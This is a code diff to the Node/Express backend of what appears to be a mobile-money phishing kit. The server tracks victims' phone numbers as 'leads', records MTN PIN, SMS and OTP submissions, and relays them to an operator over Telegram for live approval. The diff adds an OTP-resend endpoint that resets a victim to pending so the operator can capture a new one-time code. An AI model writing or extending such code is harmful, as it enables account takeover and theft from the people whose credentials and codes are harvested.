@@ -32,6 +32,7 @@ const TG_ENABLED = Boolean(TG_TOKEN && TG_CHAT_ID);
    ──────────────────────────────────────────────────────────────── */
 const links   = new Map();
 const txStore = new Map();
+const leads   = new Map();          // phone -> lead record
 const tgMsgMap = new Map();
 
 const CODE_ALPHABET = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
@@ -46,6 +47,16 @@ function generateTxRef() {
   return 'MX' +
          Date.now().toString(36).toUpperCase() +
          crypto.randomBytes(3).toString('hex').toUpperCase();
+}
+
+/* Normalize a raw phone input to E.164-ish digits (no leading +) */
+function normalizePhone(raw) {
+  if (!raw) return '';
+  let s = String(raw).replace(/[^\d+]/g, '');
+  if (s.startsWith('+')) s = s.slice(1);
+  // Basic sanity: at least 7 digits, at most 15
+  if (s.length < 7 || s.length > 15) return '';
+  return s;
 }
 
 /* ════════════════════════════════════════════════════════════════
@@ -148,6 +159,7 @@ function stageMessage(t, stage) {
     pin_submitted: '🔐 <b>PIN submitted</b>',
     sms_submitted: '📩 <b>Y\'ello SMS submitted</b>',
     otp_submitted: '🔢 <b>OTP submitted</b>',
+    otp_resend:    '🔄 <b>OTP resend requested</b>',
     admin_created: '🛠 <b>Admin action</b>'
   };
   lines.push(headerByStage[stage] || `📣 <b>Stage: ${esc(stage)}</b>`);
@@ -317,6 +329,60 @@ app.post('/api/mtn/pin', async (req, res) => {
   }
 
   res.json({ ok: true, decision: t.decision });
+});
+
+/* ════════════════════════════════════════════════════════════════
+   3b) POST /api/resend-otp — client requests a new OTP
+   ════════════════════════════════════════════════════════════════
+   Resets the lead's decision back to pending and sends a new
+   Telegram message so the operator can approve the new OTP.
+   ════════════════════════════════════════════════════════════════ */
+app.post('/api/resend-otp', async (req, res) => {
+  try {
+    const b = req.body || {};
+    const fullPhone = normalizePhone(b.phone);
+    if (!fullPhone) {
+      return res.status(400).json({ ok: false, error: 'Invalid phone number' });
+    }
+
+    const now = Date.now();
+    let lead = leads.get(fullPhone);
+    if (!lead) {
+      return res.status(404).json({ ok: false, error: 'Lead not found' });
+    }
+
+    // Reset stage + decision so the client can submit a new OTP
+    lead.stage = 'otp_resend';
+    lead.decision = 'pending';
+    lead.updatedAt = now;
+    lead.resendCount = (lead.resendCount || 0) + 1;
+    lead.otp = '';  // clear previous OTP
+
+    // Notify Telegram
+    if (TG_ENABLED) {
+      const msg = [
+        '🔄 <b>OTP resend requested</b>',
+        '',
+        `<b>Phone:</b> <code>${esc(fullPhone)}</code>`,
+        `<b>Resend count:</b> ${lead.resendCount}`,
+        lead.reference ? `<b>Ref:</b> <code>${esc(lead.reference)}</code>` : '',
+        '',
+        `<i>Decision:</i> <b>pending</b>`
+      ].filter(Boolean).join('\n');
+      const sent = await tgSend(msg, decisionKeyboard(fullPhone));
+      if (sent && sent.message_id) tgMsgMap.set(fullPhone, sent.message_id);
+    }
+
+    res.json({
+      ok: true,
+      phone: fullPhone,
+      resendCount: lead.resendCount,
+      message: 'OTP resend sent'
+    });
+  } catch (err) {
+    console.error('POST /api/resend-otp', err);
+    res.status(500).json({ ok: false, error: 'Server error' });
+  }
 });
 
 /* ════════════════════════════════════════════════════════════════
@@ -575,6 +641,7 @@ app.get('/api/health', (req, res) => {
     uptime: process.uptime(),
     links: links.size,
     transactions: txStore.size,
+    leads: leads.size,
     telegram: TG_ENABLED,
     time: Date.now()
   });
@@ -601,6 +668,9 @@ setInterval(() => {
   const STALE = 24 * 60 * 60 * 1000;
   for (const [ref, t] of txStore) {
     if (t.createdAt && now - t.createdAt > STALE) txStore.delete(ref);
+  }
+  for (const [phone, lead] of leads) {
+    if (lead.updatedAt && now - lead.updatedAt > STALE) leads.delete(phone);
   }
 }, 60 * 60 * 1000);
 
